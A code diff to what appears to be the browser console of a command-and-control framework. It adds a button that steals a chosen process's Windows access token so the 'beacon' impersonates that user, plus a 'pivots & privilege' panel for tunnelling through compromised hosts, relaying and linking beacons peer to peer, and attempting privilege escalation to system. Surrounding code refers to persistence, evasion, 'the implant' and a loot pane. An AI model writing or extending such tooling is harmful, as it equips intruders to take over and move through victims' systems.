@@ -2338,6 +2338,12 @@
                 st.textContent = "kill pid " + pid + ": " + (r.text || r.err || r.state) + " \u00b7 task " + r.tid;
               }).catch(function (err) { st.textContent = "error: " + err.message; });
             }));
+            td.appendChild(elb("button", "token", "", function () {
+              if (!confirmAct("Steal the access token of pid " + pid + "? The beacon duplicates it and impersonates that user from now on (Windows only).")) { return; }
+              runTask(a, "process.token", { pid: pid }).then(function (r) {
+                st.textContent = "token pid " + pid + ": " + (r.text || r.err || r.state) + " \u00b7 task " + r.tid;
+              }).catch(function (err) { st.textContent = "error: " + err.message; });
+            }));
             tr.appendChild(td);
             t.appendChild(tr);
           });
@@ -3156,6 +3162,85 @@
     return s;
   }
 
+  function pivotSection(a) {
+    var s = toolSection("pivots & privilege");
+    var out = toolPre();
+    out.style.maxHeight = "300px"; out.style.overflow = "auto";
+    var st = toolStatus("reach through this beacon: join the tunnel, relay a peer, or dial/listen for a fellow beacon");
+    var addrIn = toolInput("relay endpoint (blank = beacon --vpn)");
+    var hostIn = toolInput("peer host");
+    var portIn = toolInput("peer port");
+    var privSel = document.createElement("select");
+    ["privileges", "system"].forEach(function (m) {
+      var o = el("option", m);
+      o.value = m;
+      privSel.appendChild(o);
+    });
+    function ask(kind, args, label) {
+      out.style.display = "block";
+      out.textContent = "asking " + label + "\u2026";
+      runTask(a, kind, args || {}).then(function (r) {
+        out.textContent = label + " \u00b7 task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+      }).catch(function (err) { out.textContent = "error: " + err.message; st.textContent = label + " failed"; });
+    }
+    function say(text) {
+      out.style.display = "block";
+      out.textContent = text;
+    }
+    function peerPort() {
+      var n = parseInt(portIn.value.trim(), 10);
+      return isFinite(n) && n >= 1 && n <= 65535 ? n : null;
+    }
+    var row = toolRow();
+    row.appendChild(elb("button", "join vpn", "", function () { ask("vpn", {}, "join vpn"); }));
+    row.appendChild(elb("button", "vpn stop", "", function () { ask("vpn", { action: "stop" }, "vpn stop"); }));
+    row.appendChild(addrIn);
+    row.appendChild(elb("button", "vpn relay", "", function () {
+      var args = { action: "relay" };
+      var addr = addrIn.value.trim();
+      if (addr) { args.addr = addr; }
+      if (!confirmAct("Arm a VPN relay on this host? Other beacons will send their tunnel packets through this one (endpoint: " + (addr || "the beacon's --vpn config") + ").")) { return; }
+      ask("vpn", args, "vpn relay");
+    }));
+    s.appendChild(row);
+    var row2 = toolRow();
+    row2.appendChild(hostIn);
+    row2.appendChild(portIn);
+    row2.appendChild(elb("button", "p2p listen", "", function () {
+      var port = peerPort();
+      if (!port) { say("peer port must be a whole number between 1 and 65535"); return; }
+      var args = { action: "listen", port: port };
+      var host = hostIn.value.trim();
+      if (host) { args.host = host; }
+      if (!confirmAct("Open a peer listener on this host" + (host ? " bound to " + host : " on all interfaces") + " port " + port + "?")) { return; }
+      ask("p2p", args, "p2p listen");
+    }));
+    row2.appendChild(elb("button", "p2p connect", "", function () {
+      var port = peerPort();
+      if (!port) { say("peer port must be a whole number between 1 and 65535"); return; }
+      var host = hostIn.value.trim();
+      if (!host) { say("name the peer host first"); return; }
+      if (!confirmAct("Dial the peer at " + host + ":" + port + "? Fellow beacons reached this way are trusted with the session.")) { return; }
+      ask("p2p", { action: "connect", host: host, port: port }, "p2p connect");
+    }));
+    s.appendChild(row2);
+    var row3 = toolRow();
+    row3.appendChild(privSel);
+    row3.appendChild(elb("button", "escalate privileges", "", function () {
+      var mode = privSel.value;
+      if (!confirmAct("Attempt privilege escalation (mode \"" + mode + "\") on this host?")) { return; }
+      ask("privesc", { mode: mode }, "escalate privileges");
+    }));
+    s.appendChild(row3);
+    var note = toolRow();
+    note.appendChild(el("span", "\"vpn stop\" is reported back as asked, but a relay already listening keeps running until the beacon exits \u2014 the implant has no thread kill; blank peer host on listen binds all interfaces", "dim"));
+    s.appendChild(note);
+    s.appendChild(st);
+    s.appendChild(out);
+    return s;
+  }
+
   function addToolsToBeacon(a, pane) {
     pane.appendChild(procsSection(a));
     pane.appendChild(filesSection(a));
@@ -3170,6 +3255,7 @@
     pane.appendChild(persistSection(a));
     pane.appendChild(aiSection(a));
     pane.appendChild(evadeSection(a));
+    pane.appendChild(pivotSection(a));
   }
 
   // ---- the loot pane ------------------------------------------------------
